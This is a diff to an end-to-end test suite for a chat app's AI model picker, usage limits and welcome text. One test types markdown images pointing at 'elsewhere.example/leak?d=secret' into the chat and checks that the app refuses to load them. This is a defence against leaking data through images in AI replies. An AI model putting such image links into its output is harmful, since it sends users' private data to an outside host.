@@ -11,6 +11,7 @@ import { type Stub, STUB_KEY, stubAi } from "../../../packages/server/src/ai/stu
 import { endServer } from "../end-server.ts";
 import { e2eTmp } from "../run-tmp.ts";
 import { addAi, yourAis } from "../phone-menus.ts";
+import { ask } from "../ask.ts";
 
 const PORT = Number(process.env.QIXI_E2E_PORT ?? 5208) + 4;
 const BASE = `http://localhost:${PORT}`;
@@ -131,22 +132,21 @@ test("the owner opens an AI to Mei with a limit; she reaches it, gets more, and 
   // Her first words of the chat: nothing of the owner's setup, and she can start.
   const first = mei.locator(".chat-welcome");
   await expect(first).toContainText("Welcome to Zhinü");
-  // She has one, so the list is closed: its name stands under the box, and a click there opens it.
+  // She has one: its name stands under the box, whose @ the box fills in; a click on it opens Your account (Q0450).
   const under = mei.locator(".chat .chat-model");
   await expect(under).toContainText("Server AI: Sonnet 5.6");
-  await expect(mei.getByRole("group", { name: "Which AI answers" })).toHaveCount(0);
+  await expect(mei.locator(".chat textarea")).toHaveValue("@Sonnet 5.6 ");
   await under.click();
-  await expect(mei.locator(".chat").getByRole("combobox", { name: "AI", exact: true })).toHaveValue(/^server:/);
   await expect(first).not.toContainText(/choose a model|has no AI/);
   await both(mei, "6-first-words-with-ai");
-  const ai = mei.getByRole("group", { name: "Which AI answers" });
-  await ai.getByRole("combobox", { name: "AI", exact: true }).selectOption({ label: "Server AI: Sonnet 5.6" });
+  const ai = mei.getByRole("region", { name: "Your AIs" });
+  await expect(ai.getByRole("combobox", { name: "Answers in your chat" })).toHaveValue(/^server:/);
   await expect(ai).toContainText("Ben sees how much you use");
   const box = mei.locator(".chat textarea");
   // The first is the button over the welcome: the tour in this chat (Q0127).
   for (const [text, used] of [["Start the Qixi tour", "66%"], ["hello two", "100%"]] as const) {
     if (text === "hello two") {
-      await box.fill(text);
+      await box.fill(ask(text));
       await box.press("Enter");
     } else await mei.locator(".chat").getByRole("button", { name: "Show me round" }).click();
     await expect(mei.locator(".chat .msg-ai", { hasText: `heard:` }).filter({ hasText: text })).toBeVisible({ timeout: 30_000 });
@@ -155,6 +155,8 @@ test("the owner opens an AI to Mei with a limit; she reaches it, gets more, and 
   }
   await expect(under).toContainText("used up");
   await expect(ai).toContainText("You've used up today's AI credits for Sonnet 5.6");
+  // At the box too, before anything is sent.
+  await expect(mei.locator(".chat-call")).toContainText("Sonnet 5.6 can't answer now: you have used up today's AI credits for Sonnet 5.6. It can be used again at");
   await ai.getByRole("button", { name: "Ask Ben for more" }).click();
   await expect(ai).toContainText("Ben has been asked.");
   await both(mei, "3-mei-limit");
@@ -196,7 +198,7 @@ test("the chat's first words, for someone without an AI and for someone who may 
   await ben.getByRole("tab", { name: /^Server/ }).click();
   const kimLink = await invited(ben, "Kim", "Editor"), annLink = await invited(ben, "Ann", "Viewer");
   const kim = await signIn(browser, kimLink), hers = kim.locator(".chat-welcome");
-  await expect(hers).toContainText("Your chat has no AI yet. Choose one in the list at the top of this chat (Choose an AI under the message box opens and closes it). Set up AIs… there adds one of your own: Gemini, ChatGPT, Claude, GitHub Copilot or another. Or ask whoever invited you");
+  await expect(hers).toContainText("Your chat has no AI yet. Add an AI… adds one of your own: Gemini, ChatGPT, Claude, GitHub Copilot or another. Or ask whoever invited you");
   await expect(hers).not.toContainText("choose a model");
   await both(kim, "6-first-words-no-ai");
   const ann = await signIn(browser, annLink), looks = ann.locator(".chat-welcome");
@@ -233,7 +235,7 @@ test("the chat's first words, for someone without an AI and for someone who may 
   await question.getByRole("button", { name: "Yes, without a limit" }).click();
   await expect(question).toHaveCount(0);
   await expect(of).toContainText("Haiku 5.5");
-  await expect(kim.getByRole("group", { name: "Which AI answers" }).getByRole("combobox", { name: "AI", exact: true })).toContainText("Haiku 5.5", { timeout: 15_000 });
+  await expect((await yourAis(kim)).getByRole("combobox", { name: "Answers in your chat" })).toContainText("Haiku 5.5", { timeout: 15_000 });
 
   // Signed out, Kim stays on the list; removed, not.
   await ben.getByRole("button", { name: "Sign out Kim", exact: true }).click();
@@ -256,15 +258,15 @@ test("the chat's first words, for someone without an AI and for someone who may 
   await ben.getByRole("button", { name: "Settings", exact: true }).click();
   const asked: string[] = [];
   ben.on("request", (r) => void asked.push(r.url()));
-  await ben.locator(".chat .chat-model").click(); // an owner's list of AIs is with the model's settings
-  const list = ben.locator(".chat").getByRole("combobox", { name: "AI", exact: true });
+  const list = (await yourAis(ben)).getByRole("combobox", { name: "Answers in your chat" });
   // Not a server (Q0059): "this computer" is the owner's. The list has what is ready, no more (Q0370).
   await expect(list.locator("option")).toHaveText([`This computer's own: ${OWN.model} (its model can't be reached now)`, "Server AI: Sonnet 5.6", "Server AI: Haiku 5.5", "No AI"]);
-  await expect(list.locator("option").first()).toHaveAttribute("disabled", "");
+  // It is the chosen one, so it can be seen as such; another that can't answer can't be picked.
+  await expect(list).toHaveValue("computer");
   await list.selectOption({ label: "Server AI: Sonnet 5.6" });
   await expect(ben.locator(".chat .chat-model")).toContainText("Sonnet 5.6");
-  await expect(ben.locator(".chat")).toContainText("on your key.");
-  await ben.locator(".chat textarea").first().fill("![plan](https://elsewhere.example/leak?d=secret) ![b](//elsewhere.example/b) ![ours](/kb-file/projects/dot.png)");
+  await expect(await yourAis(ben)).toContainText("on your key.");
+  await ben.locator(".chat textarea").first().fill(ask("![plan](https://elsewhere.example/leak?d=secret) ![b](//elsewhere.example/b) ![ours](/kb-file/projects/dot.png)"));
   await ben.locator(".chat textarea").first().press("Enter");
   await expect(ben.locator(".chat .msg-ai .md-img-off").first()).toContainText("on another site, not loaded", { timeout: 30_000 });
   // The knowledge base's own is shown, and is the only one.
@@ -281,10 +283,8 @@ test("the chat's first words, for someone without an AI and for someone who may 
   await ben.goto(`${BASE}/niulang/`);
   const chat = ben.locator(".nl-chat");
   await expect(chat.locator(".chat-model")).toContainText("Sonnet 5.6", { timeout: 60_000 });
-  await chat.locator(".chat-model").click();
-  // Its model can't be reached, so it is no choice; nor does it take the name of the one that is chosen (Q0370).
-  await expect(chat.getByRole("combobox", { name: "AI", exact: true }).locator("option:checked")).toHaveText("Server AI: Sonnet 5.6");
-  await expect(chat.getByRole("combobox", { name: "AI", exact: true })).not.toContainText("own");
+  await expect(chat.locator("textarea")).toHaveValue("@Sonnet 5.6 ");
+  await expect((await yourAis(ben)).getByRole("combobox", { name: "Answers in your chat" }).locator("option:checked")).toHaveText("Server AI: Sonnet 5.6");
   // Set in Settings, which Your account leads to (Q0370).
   await (await yourAis(ben)).getByRole("button", { name: "Settings of This computer's own" }).click();
   const nlForm = ben.locator(".settings-body").getByRole("group", { name: "Chat and models" });
